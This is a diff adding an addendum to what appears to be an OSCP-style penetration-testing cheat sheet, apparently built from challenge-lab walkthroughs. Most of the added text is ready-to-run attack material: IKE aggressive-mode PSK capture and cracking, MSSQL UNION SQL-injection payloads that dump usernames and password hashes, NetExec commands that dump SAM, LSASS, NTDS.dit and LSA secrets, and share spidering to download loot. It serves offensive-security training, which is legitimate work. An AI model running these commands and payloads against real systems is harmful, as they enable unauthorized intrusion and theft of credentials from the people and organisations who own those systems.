@@ -936,6 +936,73 @@ snmpbulkwalk -v2c -c public $IP                         # faster than snmpwalk; 
 # [ADDENDUM-PARITY-5]  8-challenge-lab sweep (Secura, Medtech, OSCP-A/B/C, Zeus, Poseidon, Laser)
 > Went through all 8 OSCP challenge-lab walkthroughs. **~95% was already covered** — these are the genuine additions. The labs also use many **app-specific RCEs** (Aerospike CVE-2020-13151, Mobile Mouse, Usermin 1.820, Vesta CP, FreeSWITCH mod_event_socket, unisql) — all handled by the generic flow: **identify version → `searchsploit` → run the PoC** (`[EXPLOIT-RESEARCH]`). Don't memorize them.
 
+# [ADDENDUM-PARITY-6]  protocol1337 notes sweep (final parity)
+> Reviewed protocol1337.com/notes against this KB. **~95% was already covered** (same services, ligolo/chisel, rid-brute, lsassy, xp_dirtree, windapsearch, /dev/tcp checks, impacket psexec/PtH, log poisoning, php filter chain, Potato, etc.). These are the **genuine additions** worth keeping.
+
+### [PARITY6-NMAP-VULNERS]  version → CVE list, offline-ish NSE
+```bash
+sudo nmap -sV --script vulners -p <port> $IP     # maps each service version to known CVEs (CVSS-ranked)
+# complements --script vuln ; great first pass on an odd service/version → then searchsploit the CVEs
+```
+
+### [PARITY6-IKE]  Port 500/UDP — IKE / IPsec VPN (aggressive mode → crack PSK) → `[ENUM-MISC-PORTS]`
+A VPN gateway in **aggressive mode** hands you a **PSK hash** pre-auth → crack it offline → VPN creds (often reused).
+```bash
+sudo ike-scan $IP                                 # is it IKE? grab the handshake
+sudo ike-scan --id=<group/rtr-id> $IP -A -M -P ike.psk   # -A aggressive, -M multiline, -P save PSK hash to file
+psk-crack -d /usr/share/wordlists/rockyou.txt ike.psk    # crack the captured PSK offline
+```
+- **Leads to:** VPN PSK → reuse as a credential; decrypt/connect. Rare but real on OSCP-adjacent boxes.
+
+### [PARITY6-MSSQL-STRINGAGG]  modern MSSQL UNION-SQLi extraction → `[SQLI-MSSQL]`, `[ENUM-MSSQL]`
+When you have UNION SQLi into MSSQL, `STRING_AGG` dumps a whole column in ONE request (cleaner than `FOR XML PATH`):
+```sql
+-- databases:
+-1 UNION SELECT STRING_AGG(name, ':'), 2 FROM master..sysdatabases--
+-- tables in a db:
+-1 UNION SELECT STRING_AGG(table_name, ':'), 2 FROM <DB>.information_schema.tables--
+-- columns of a table:
+-1 UNION SELECT STRING_AGG(column_name, ':'), 2 FROM <DB>.information_schema.columns WHERE table_name='users'--
+-- dump user:hash pairs:
+-1 UNION SELECT STRING_AGG(username + ':' + password_hash, '|'), '2' FROM <DB>..users--
+```
+(Then `xp_dirtree \\<KALI>\x` + `responder -I tun0 -A` to capture the SQL service account's NetNTLMv2 — already in `[ENUM-MSSQL]`.)
+
+### [PARITY6-NXC-CREDDUMP]  NetExec credential-dump modules + clean one-liners → `[AD-DCSYNC]`, `[PARITY2-CRED-DUMP]`
+```bash
+nxc smb $IP -u user -p pass --sam                           # local SAM hashes
+nxc smb $IP -u user -p pass -M lsassy                       # dump LSASS remotely (needs admin)
+nxc smb $IP -u user -p pass -M nanodump                     # LSASS via nanodump (quieter) — the one we were missing
+nxc smb $IP -u user -p pass -M ntdsutil                     # dump NTDS.dit on a DC
+nxc smb $IP -u user -p pass --lsa                            # LSA secrets (cached creds, service acct pw)
+# build a clean user list from RID brute (feeds spraying/roasting):
+nxc smb $IP -u guest -p '' --rid-brute | grep -i 'SidTypeUser' | awk '{print $6}' | cut -d'\' -f2 | tee users.txt
+```
+
+### [PARITY6-NXC-SMB-QOL]  NetExec SMB quality-of-life → `[ENUM-SMB]`
+```bash
+nxc smb $IP -u guest -p '' -M spider_plus -o DOWNLOAD_FLAG=True   # auto-download readable shares to ./ (loot fast)
+nxc smb $IP -u user -p pass --generate-hosts-file hosts          # emit a ready /etc/hosts block (domain+hostnames)
+```
+
+### [PARITY6-SMTP-SWAKS]  test SMTP auth cleanly → `[ENUM-SMTP]`
+```bash
+swaks --server $IP --auth LOGIN --auth-user <user> --auth-password <pass> --quit-after AUTH   # validate creds / open relay
+```
+
+### [PARITY6-TRANSFER-FIXES]  file-transfer fixes → `[FILETRANSFER-QUICK]`
+```bash
+scp -O -i id_rsa file user@$IP:/path/        # -O = OLD/legacy SCP protocol — use when modern scp fails on old sshd
+timeout 3 bash -c 'echo > /dev/tcp/$IP/443' && echo open || echo blocked   # quick egress-port check before a transfer
+```
+
+### [PARITY6-MYSQL-SSL]  MySQL "SSL required" fix → `[ENUM-MYSQL]`
+```bash
+mysql -h $IP -u <user> -p --skip-ssl                 # fixes "... expecting SSL / SSL connection error" on some MariaDB
+```
+
+---
+
 ## [WEB-TEXT4SHELL]  CVE-2022-42889 (Text4Shell — Apache Commons Text 1.5–1.9)
 Log4Shell's cousin: string interpolation → RCE. Drop into any reflected input / search field:
 ```
